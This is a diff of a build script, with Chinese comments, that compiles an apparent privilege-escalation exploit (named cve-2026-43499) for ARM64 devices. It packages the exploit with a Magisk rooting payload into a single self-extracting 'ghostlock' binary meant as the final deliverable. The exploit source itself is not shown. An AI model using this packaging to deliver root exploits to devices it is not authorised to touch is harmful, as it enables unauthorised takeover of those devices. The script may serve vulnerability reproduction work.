@@ -120,22 +120,50 @@ $CC $COMMON -fPIC \
 cp -f build/embed/cve_exp64_arm64 "$OUT/cve-exp64"
 cp -f build/embed/hu_arm64 "$OUT/hu"
 
-# ---- [5/5] ghostlock：单文件入口（内嵌 .so + hu）----
-echo "[5/5] ghostlock (static, 单文件提权入口)"
+# ---- [5/5] ghostlock-core：提权核心（内嵌 .so + hu）----
+echo "[5/5] ghostlock-core (static, 提权核心，供 onefile 内嵌)"
 cp -f "$OUT/cve-2026-43499" build/embed/ghostlock_cve.so
 cp -f build/embed/hu_arm64  build/embed/ghostlock_hu
 $CC $COMMON -fno-pie -pthread \
   src/ghostlock/ghostlock.c src/ghostlock/ghostlock_blob.S \
-  -static -Wl,--strip-all -o "$OUT/ghostlock" 2> build/ghostlock.log \
-  || { echo FAIL ghostlock; tail -30 build/ghostlock.log; exit 1; }
+  -static -Wl,--strip-all -o build/embed/ghostlock_core 2> build/ghostlock.log \
+  || { echo FAIL ghostlock-core; tail -30 build/ghostlock.log; exit 1; }
 
-# 同步到 repro/bin/，让 repro/*.sh 直接可用
+# ---- [6/6] ghostlock：onefile 自解压总入口（最终唯一交付）----
+echo "[6/6] ghostlock (onefile, 自解压 + 多模式分发)"
+STAGE=build/onefile_staging
+rm -rf "$STAGE"
+mkdir -p "$STAGE/.ghostlock-bundle" "$STAGE/magisk-adb/assets"
+cp -f build/embed/ghostlock_core "$STAGE/.ghostlock-bundle/ghostlock"
+cp -f ../repro/ghostlock.sh      "$STAGE/.ghostlock-bundle/ghostlock.sh"
+cp -f ../repro/payload/magisk-43499-device.sh "$STAGE/magisk-adb/setup.sh"
+cp -f ../repro/payload/grant.sh             "$STAGE/magisk-adb/grant.sh"
+for f in busybox magisk magisk32 magiskboot magiskinit magiskpolicy; do
+  cp -f "../repro/magisk-payload/arm64-v8a/$f" "$STAGE/magisk-adb/$f"
+done
+for f in addon.d.sh app_functions.sh boot_patch.sh module_installer.sh uninstaller.sh util_functions.sh; do
+  cp -f "../repro/magisk-payload/assets/$f" "$STAGE/magisk-adb/assets/$f"
+done
+
+# 生成 .incbin 汇编与 manifest（绝对路径，正斜杠）
+STAGE_ABS="$(cd "$STAGE" && { pwd -W 2>/dev/null || pwd; })"
+"$PY" ../tools/pack_onefile.py "$STAGE_ABS" \
+  build/onefile_blob.S src/ghostlock/onefile_manifest.h \
+  || { echo FAIL pack_onefile; exit 1; }
+
+$CC $COMMON -fno-pie -pthread -Isrc/ghostlock \
+  src/ghostlock/onefile.c build/onefile_blob.S \
+  -static -Wl,--strip-all -o "$OUT/ghostlock" 2> build/onefile.log \
+  || { echo FAIL onefile; tail -30 build/onefile.log; exit 1; }
+
+# 最终交付：repro/bin 只放一个 ghostlock（onefile）。中间产物留在 build/。
 RB="$(cd .. && pwd)/repro/bin"
 mkdir -p "$RB"
-cp -f "$OUT/cve-2026-43499" "$RB/"
-cp -f "$OUT/cve-exp64"      "$RB/"
-cp -f "$OUT/hu"             "$RB/"
-cp -f "$OUT/ghostlock"      "$RB/"
+cp -f "$OUT/ghostlock" "$RB/ghostlock"
+# 保留独立四件套到 build 便于调试/降级，不再进入 repro/bin
+cp -f "$OUT/cve-2026-43499" "$OUT/cve-exp64" "$OUT/hu" build/embed/ 2>/dev/null || true
+# 清理旧版 repro/bin 里可能残留的多文件
+rm -f "$RB/cve-2026-43499" "$RB/cve-exp64" "$RB/hu"
 
 echo
 echo "============ BUILD OK ($T) ============"
@@ -151,21 +179,26 @@ if command -v cygpath >/dev/null 2>&1; then
 fi
 echo "自检（推荐）:"
 echo "  $PY ../tools/verify_offsets.py --target-h src/targets/$T/target.h \\"
-echo "      --clang \"$CC_PY\" --build-dir . --binary \"$OUT/cve-2026-43499\" --binary \"$OUT/ghostlock\""
-echo "  $PY ../tools/check_ghostlock_blobs.py ../repro/bin"
+echo "      --clang \"$CC_PY\" --build-dir . --binary \"$OUT/cve-2026-43499\" --binary \"build/embed/ghostlock_core\""
+echo "  $PY ../tools/check_onefile.py ../repro/bin/ghostlock $STAGE"
 echo "注意：exp64 已 .incbin 进 cve-2026-43499，改 exp64 后必须重跑本脚本。"
 echo
-if [ -f ../tools/check_ghostlock_blobs.py ]; then
-  echo "[verify] ghostlock 内嵌载荷一致性:"
-  "$PY" ../tools/check_ghostlock_blobs.py ../repro/bin || exit 1
+if [ -f ../tools/check_onefile.py ]; then
+  echo "[verify] onefile 内嵌资源一致性:"
+  # 原生 Windows Python 不认 MSYS 路径，转 Windows 形式
+  CHECK_GL="$RB/ghostlock"; CHECK_STG="$STAGE"
+  if command -v cygpath >/dev/null 2>&1; then
+    CHECK_GL="$(cygpath -m "$CHECK_GL")"; CHECK_STG="$(cygpath -m "$CHECK_STG")"
+  fi
+  "$PY" ../tools/check_onefile.py "$CHECK_GL" "$CHECK_STG" || exit 1
 fi
 if [ -f ../tools/verify_offsets.py ]; then
   echo "[verify] 偏移/预处理/二进制自检:"
   "$PY" ../tools/verify_offsets.py --target-h "src/targets/$T/target.h" \
     --clang "$CC_PY" --build-dir . \
-    --binary "$OUT/cve-2026-43499" --binary "$OUT/ghostlock" || exit 1
+    --binary "$OUT/cve-2026-43499" --binary "build/embed/ghostlock_core" || exit 1
 fi
 if command -v sha256sum >/dev/null 2>&1; then
   echo "[sha256]"
-  (cd "$RB" && sha256sum cve-2026-43499 cve-exp64 hu ghostlock | tee SHA256SUMS)
+  (cd "$RB" && sha256sum ghostlock | tee SHA256SUMS)
 fi
